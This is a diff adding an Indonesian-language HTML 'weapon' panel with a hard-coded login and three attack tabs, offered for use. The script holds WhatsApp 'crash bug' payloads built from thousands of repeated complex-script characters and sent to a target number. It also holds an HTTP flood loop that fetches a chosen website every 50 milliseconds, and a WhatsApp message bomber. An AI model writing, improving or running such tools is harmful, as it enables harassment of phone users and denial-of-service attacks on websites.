@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>ALIX LOZ | V8 FINAL WEAPON</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;900&family=JetBrains+Mono:wght@400&display=swap');
+        * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+        body { background: #050505; color: #fff; font-family: 'Orbitron', sans-serif; overflow: hidden; height: 100vh; }
+        body::before {
+            content: ""; position: fixed; inset: 0;
+            background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.3) 50%), linear-gradient(90deg, rgba(0, 255, 0, 0.03), rgba(0, 255, 0, 0.01), rgba(0, 255, 0, 0.03));
+            background-size: 100% 3px, 3px 100%; z-index: 1000; pointer-events: none;
+        }
+        #login-gate { position: fixed; inset: 0; background: #000; display: flex; justify-content: center; align-items: center; z-index: 5000; }
+        .login-box { background: #0a0a0a; border: 2px solid #0f0; padding: 30px; border-radius: 15px; text-align: center; box-shadow: 0 0 25px #0f0; width: 320px; }
+        input, textarea { width: 100%; padding: 15px; margin-top: 15px; background: #111; border: 1px solid #0f0; color: #0f0; border-radius: 10px; font-family: 'JetBrains Mono'; outline: none; box-shadow: inset 0 0 5px #0f0; }
+        .btn-auth { width: 100%; padding: 15px; background: #0f0; color: #000; border: none; font-weight: 900; border-radius: 10px; margin-top: 20px; font-family: 'Orbitron'; cursor: pointer; text-transform: uppercase; }
+        #main-console { display: none; padding: 30px 20px; max-width: 450px; margin: 0 auto; height: 100%; }
+        .header h1 { font-size: 1.8rem; text-align: center; text-shadow: 0 0 20px #0f0; margin-bottom: 5px; letter-spacing: 3px; }
+        .header p { text-align: center; font-size: 9px; color: #0f0; margin-bottom: 25px; font-family: 'JetBrains Mono'; }
+        .tab-content { display: none; animation: fadeIn 0.4s ease; }
+        .tab-content.active { display: block; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+        .card { background: rgba(10, 10, 10, 0.9); border: 1px solid #0f0; padding: 25px; border-radius: 20px; box-shadow: 0 0 15px rgba(0, 255, 0, 0.2); }
+        .custom-select { width: 100%; padding: 15px; background: #111; border: 1px solid #0f0; color: #0f0; border-radius: 10px; cursor: pointer; display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; font-size: 12px; }
+        .nav-bar { position: fixed; bottom: 25px; left: 50%; transform: translateX(-50%); width: 95%; background: #000; border: 1px solid #0f0; display: flex; justify-content: space-around; padding: 12px; border-radius: 20px; z-index: 2000; box-shadow: 0 0 20px #0f0; }
+        .nav-item { color: #333; font-size: 9px; text-align: center; cursor: pointer; transition: 0.3s; font-weight: bold; }
+        .nav-item.active { color: #0f0; text-shadow: 0 0 10px #0f0; transform: scale(1.1); }
+        .btn-strike { width: 100%; padding: 18px; background: #0f0; color: #000; border: none; font-weight: 900; border-radius: 12px; font-family: 'Orbitron'; cursor: pointer; box-shadow: 0 0 20px #0f0; margin-top: 15px; }
+        #bug-modal { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.85); z-index: 9000; justify-content: center; align-items: center; backdrop-filter: blur(5px); }
+        .modal-box { background: #0a0a0a; border: 2px solid #0f0; width: 85%; border-radius: 20px; padding: 20px; box-shadow: 0 0 40px #0f0; }
+        .bug-opt { padding: 15px; border-bottom: 1px solid #222; font-size: 12px; color: #fff; cursor: pointer; }
+        #alert-box { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.9); z-index: 9999; justify-content: center; align-items: center; padding: 20px; }
+        .msg-box { background: #000; border: 2px solid #0f0; padding: 30px; border-radius: 20px; text-align: center; width: 100%; max-width: 350px; }
+    </style>
+</head>
+<body>
+
+    <div id="login-gate">
+        <div class="login-box">
+            <h2 style="color:#0f0; letter-spacing:3px;">ALIX LOZ V8</h2>
+            <input type="text" id="user" placeholder="COMMANDER ID">
+            <input type="password" id="pass" placeholder="ACCESS KEY">
+            <button class="btn-auth" onclick="checkAuth()">ACTIVATE</button>
+        </div>
+    </div>
+
+    <div id="main-console">
+        <div class="header">
+            <h1 id="page-title">ARSENAL</h1>
+            <p id="status-text">SYSTEM: ONLINE | AL NOT DEV</p>
+        </div>
+
+        <!-- TAB 1: BUG WA (THE VIRUS) -->
+        <div id="tab-arsenal" class="tab-content active">
+            <div class="card">
+                <div class="custom-select" onclick="openModal()">
+                    <span id="selectedBug">☢️ BUG NUKLIR (OS CRASH)</span>
+                    <span>▼</span>
+                </div>
+                <input type="number" id="waBugNum" placeholder="TARGET PHONE (628...)">
+                <button class="btn-strike" onclick="runExec('BUG')">INJECT PAYLOAD</button>
+            </div>
+        </div>
+
+        <!-- TAB 2: DDOS -->
+        <div id="tab-ddos" class="tab-content">
+            <div class="card">
+                <h3 style="color:#0f0; font-size:12px; margin-bottom:10px;">HTTP FLOOD STRESSER</h3>
+                <input type="text" id="targetUrl" placeholder="https://target-website.com">
+                <button class="btn-strike" style="background: red;" onclick="runExec('DDOS')">START FLOODING</button>
+            </div>
+        </div>
+
+        <!-- TAB 3: SPAM WA -->
+        <div id="tab-spam" class="tab-content">
+            <div class="card">
+                <h3 style="color:#0f0; font-size:12px; margin-bottom:10px;">MESSAGE BOMBER</h3>
+                <input type="number" id="spamNum" placeholder="TARGET PHONE (628...)">
+                <textarea id="spamMsg" placeholder="Type spam message here..."></textarea>
+                <button class="btn-strike" onclick="runExec('SPAM')">SEND BOMBS</button>
+            </div>
+        </div>
+
+        <div class="nav-bar">
+            <div class="nav-item active" onclick="switchTab('arsenal', 'ARSENAL', this)">⚔️<br>BUG WA</div>
+            <div class="nav-item" onclick="switchTab('ddos', 'DDOS ATTACK', this)">📡<br>DDOS</div>
+            <div class="nav-item" onclick="switchTab('spam', 'SPAM BOMBER', this)">🚀<br>SPAM WA</div>
+        </div>
+    </div>
+
+    <div id="bug-modal" onclick="closeModal()">
+        <div class="modal-box" onclick="event.stopPropagation()">
+            <h4 style="color:#0f0; text-align:center; margin-bottom:15px;">SELECT VIRUS</h4>
+            <div class="bug-opt" onclick="setBug('☢️ BUG NUKLIR (OS CRASH)')">☢️ BUG NUKLIR (OS CRASH)</div>
+            <div class="bug-opt" onclick="setBug('💀 UI KILLER (FREEZE)')">💀 UI KILLER (FREEZE)</div>
+            <div class="bug-opt" onclick="setBug('🔥 RAM EATER (LAG)')">🔥 RAM EATER (LAG)</div>
+            <button class="btn-auth" onclick="closeModal()" style="margin-top:10px;">CANCEL</button>
+        </div>
+    </div>
+
+    <div id="alert-box">
+        <div class="msg-box">
+            <h3 style="color:#fff;">SYSTEM LOG</h3>
+            <p id="res-msg" style="color:#0f0; margin: 20px 0; font-family: 'JetBrains Mono'; font-size: 11px;"></p>
+            <button class="btn-auth" onclick="stopAll()">CLOSE</button>
+        </div>
+    </div>
+
+    <script>
+        let ddosLoop;
+        const bugPayloads = {
+            '☢️ BUG NUKLIR (OS CRASH)': 'ꦾ'.repeat(2000) + 'ᬊ'.repeat(2000),
+            '💀 UI KILLER (FREEZE)': ''.repeat(3000),
+            '🔥 RAM EATER (LAG)': 'జ్ఞా'.repeat(1500)
+        };
+
+        function checkAuth() {
+            if(document.getElementById('user').value === "AbdlaDoz" && document.getElementById('pass').value === "755") {
+                document.getElementById('login-gate').style.display = 'none';
+                document.getElementById('main-console').style.display = 'block';
+            } else { alert("ACCESS DENIED!"); }
+        }
+
+        function switchTab(id, title, el) {
+            document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+            document.getElementById('tab-'+id).classList.add('active');
+            document.getElementById('page-title').innerText = title;
+            el.classList.add('active');
+        }
+
+        function openModal() { document.getElementById('bug-modal').style.display = 'flex'; }
+        function closeModal() { document.getElementById('bug-modal').style.display = 'none'; }
+        function setBug(name) { document.getElementById('selectedBug').innerText = name; closeModal(); }
+
+        function stopAll() { clearInterval(ddosLoop); document.getElementById('alert-box').style.display = 'none'; }
+
+        function runExec(type) {
+            let info = "";
+            if(type === 'BUG') {
+                const n = document.getElementById('waBugNum').value;
+                const b = document.getElementById('selectedBug').innerText;
+                if(!n) return alert("TARGET KOSONG!");
+                window.open(`https://api.whatsapp.com/send?phone=${n}&text=${encodeURIComponent(bugPayloads[b])}`, '_blank');
+                info = `VIRUS INJECTED: ${b}<br>TARGET: ${n}<br>STATUS: PAYLOAD SENT!`;
+            } else if(type === 'DDOS') {
+                const u = document.getElementById('targetUrl').value;
+                if(!u.startsWith('http')) return alert("URL SALAH!");
+                info = `DDOS ACTIVE ON: ${u}<br>STATUS: FLOODING...`;
+                ddosLoop = setInterval(() => { fetch(u, {mode:'no-cors'}).catch(()=>{}); }, 50);
+            } else if(type === 'SPAM') {
+                const n = document.getElementById('spamNum').value;
+                const m = document.getElementById('spamMsg').value;
+                if(!n || !m) return alert("DATA TIDAK LENGKAP!");
+                window.open(`https://api.whatsapp.com/send?phone=${n}&text=${encodeURIComponent(m)}`, '_blank');
+                info = `SPAM BOMBER: ON<br>TARGET: ${n}<br>STATUS: SENT!`;
+            }
+            document.getElementById('res-msg').innerHTML = info + "<br><br>MOD BY AL NOT DEV ⚔️";
+            document.getElementById('alert-box').style.display = 'flex';
+        }
+    </script>
+</body>
+</html>
